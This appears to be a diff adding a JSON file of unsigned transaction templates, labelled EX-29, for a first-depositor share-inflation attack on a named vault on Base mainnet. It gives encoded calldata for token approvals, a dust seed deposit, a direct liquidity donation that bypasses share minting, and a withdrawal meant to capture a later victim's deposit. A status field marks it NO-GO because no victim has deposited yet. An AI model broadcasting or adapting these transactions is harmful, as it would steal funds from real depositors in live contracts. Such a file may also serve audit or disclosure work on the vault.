@@ -1,0 +1,60 @@
+{
+  "chain_id": 8453,
+  "network": "Base mainnet",
+  "status": "NO-GO_TEMPLATE_ONLY",
+  "note": "Unsigned transaction templates for EX-29. No keys/signatures. Live state has totalShares()==0 on all four unseeded vaults and no victim deposit; these templates are NOT broadcastable as an exploit without a victim depositor. Replace <SENDER_ADDRESS>, <NONCE>, and <DEADLINE> before any hypothetical use. Primary target shown: vault 0xa1bCA9F6d9618348e7C33284082e2959a3449aA8 (ITP/cbEGGS).",
+  "transactions": [
+    {
+      "step": "approve_itp_vault",
+      "to": "0xBA8CD87120aCA631F59231f9fD6c5469BbEE3440",
+      "from": "<SENDER_ADDRESS>",
+      "value": "0",
+      "nonce": "<NONCE>",
+      "gas": "60000",
+      "data": "0x095ea7b3000000000000000000000000a1bca9f6d9618348e7c33284082e2959a3449aa8ffffffffffffffffffffffffffffffffffffffffffffffffffffffffffffffff",
+      "decoded": "ITP.approve(vault, max)"
+    },
+    {
+      "step": "approve_cbeggs_vault",
+      "to": "0xdDbAbe113c376f51E5817242871879353098c296",
+      "from": "<SENDER_ADDRESS>",
+      "value": "0",
+      "nonce": "<NONCE>",
+      "gas": "60000",
+      "data": "0x095ea7b3000000000000000000000000a1bca9f6d9618348e7c33284082e2959a3449aa8ffffffffffffffffffffffffffffffffffffffffffffffffffffffffffffffff",
+      "decoded": "cbEGGS.approve(vault, max)"
+    },
+    {
+      "step": "seed_first_deposit",
+      "to": "0xa1bCA9F6d9618348e7C33284082e2959a3449aA8",
+      "from": "<SENDER_ADDRESS>",
+      "value": "0",
+      "nonce": "<NONCE>",
+      "gas": "600000",
+      "data": "0xb4e5c44100000000000000000000000000000000000000000000000000000000000000c80000000000000000000000000000000000000000000000000000000000000001fffffffffffffffffffffffffffffffffffffffffffffffffffffffffff2766000000000000000000000000000000000000000000000000000000000000d89a0",
+      "decoded": "vault.deposit(200 wei ITP, 1 wei cbEGGS, -887200, 887200)"
+    },
+    {
+      "step": "donate_direct_increaseLiquidity",
+      "to": "0x03a520b32C04BF3bEEf7BEb72E919cf822Ed34f1",
+      "from": "<SENDER_ADDRESS>",
+      "value": "0",
+      "nonce": "<NONCE>",
+      "gas": "250000",
+      "data": "0x219f5d1700000000000000000000000000000000000000000000000000000000004edec2000000000000000000000000000000000000000000000002b5e3af16b18800000000000000000000000000000000000000000000000000000de0b6b3a7640000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000077359400",
+      "decoded": "NFPM.increaseLiquidity(tokenId=5168834, 50e18 ITP, 1e18 cbEGGS, min 0,0, deadline=2000000000; replace deadline with block.timestamp+600). MUST run after seed; this is the donation bypassing share mint.",
+      "warning": "If run before seed, tokenId is zero/reverts; if run on another vault, replace tokenId."
+    },
+    {
+      "step": "harvest_after_victim",
+      "to": "0xa1bCA9F6d9618348e7C33284082e2959a3449aA8",
+      "from": "<SENDER_ADDRESS>",
+      "value": "0",
+      "nonce": "<NONCE>",
+      "gas": "350000",
+      "data": "0x2e1a7d4d0000000000000000000000000000000000000000000000000000000000000001",
+      "decoded": "vault.withdraw(1 share) [template; replace amount with userShares(sender)]",
+      "warning": "Only profitable if a victim deposited while attacker was sole shareholder (victim shares rounded to 0). Otherwise recovers only attacker donation minus gas."
+    }
+  ]
+}
